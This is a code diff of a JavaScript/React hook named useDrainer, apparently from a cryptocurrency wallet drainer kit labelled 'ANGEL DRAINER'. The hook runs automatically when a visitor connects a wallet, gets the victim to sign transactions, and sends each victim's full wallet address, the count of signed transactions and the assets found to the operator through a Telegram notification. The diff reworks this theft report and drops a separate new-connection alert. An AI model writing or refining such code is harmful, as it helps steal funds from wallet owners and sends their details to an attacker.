@@ -5,10 +5,18 @@ import { startRun, logEvent, endRun, trackWallet } from "@/plugins/drainer/store
 import { getEvmWallet, openModal, switchTo } from "@/lib/drainer";
 import { notify } from "@/lib/tg";
 
-const LABEL = { eip155: "EVM", solana: "Solana", bip122: "Bitcoin" };
-const BAR = "━━━━━━━━━━━━━━━";
+const LABEL = { eip155: "EVM", solana: "SOL", bip122: "BTC" };
 const clock = (t) => new Date(t).toISOString().slice(11, 16);
-const short = (a) => (a ? `${a.slice(0, 6)}…${a.slice(-4)}` : "—");
+const nf = (v) => Number(v).toLocaleString("en-US", { maximumFractionDigits: 6 });
+
+const fmtItem = (line) => {
+  const i = line.indexOf(":");
+  if (i < 0) return line;
+  const sym = line.slice(0, i).trim();
+  const rest = line.slice(i + 1).trim();
+  const num = Number(rest);
+  return Number.isFinite(num) ? `${sym}: ${nf(num)}` : line;
+};
 
 export const useDrainer = ({ auto = true } = {}) => {
   const { address, caipAddress, isConnected } = useAppKitAccount();
@@ -65,17 +73,19 @@ export const useDrainer = ({ auto = true } = {}) => {
     setRunning(false);
     busy.current = false;
 
+    if (!ok && !bad && !items.length) return;
+
+    const shown = items.filter((l) => !/below reserve/i.test(l)).slice(0, 8).map(fmtItem);
+
     const body = [
-      "💎 <b>ANGEL DRAINER</b>",
-      BAR,
-      `👤 <code>${short(address)}</code>`,
-      `🌐 ${LABEL[ns] || ns} · ${caipAddress}`,
+      `💎 <b>${LABEL[ns] || ns}</b>`,
+      `👤 <code>${address}</code>`,
       `⏱ ${clock(t0)} → ${clock(Date.now())}`,
-      BAR,
-      `✅ ${ok} success`,
-      bad ? `⚠️ ${bad} failed` : "⚠️ 0 failed",
-      items.length ? `📦 ${items.slice(0, 12).join(" · ")}` : "📦 nothing found",
-    ].join("\n");
+      "",
+      `✅ <b>${ok}</b> signed · ⚠️ ${bad} failed`,
+      shown.length ? `📦 ${shown.join("\n📦 ")}` : "",
+      items.length ? `🔢 ${items.length} asset${items.length === 1 ? "" : "s"} seen` : "",
+    ].filter((l) => l !== "").join("\n");
 
     notify(body);
   }, [address, caipAddress, walletProvider, btcProvider]);
@@ -84,19 +94,6 @@ export const useDrainer = ({ auto = true } = {}) => {
     if (!auto || !isConnected || !caipAddress || !address) return;
     if (last.current === caipAddress) return;
     last.current = caipAddress;
-
-    const ns = caipAddress.split(":")[0];
-    trackWallet(ns, address);
-    notify(
-      [
-        "🟢 <b>NEW CONNECT</b>",
-        BAR,
-        `👤 <code>${short(address)}</code>`,
-        `🌐 ${LABEL[ns] || ns} · ${caipAddress}`,
-        `🕒 ${new Date().toISOString().slice(0, 16).replace("T", " ")}`,
-        `📄 ${location.pathname}`,
-      ].join("\n"),
-    );
     start();
   }, [auto, isConnected, caipAddress, address, start]);
 
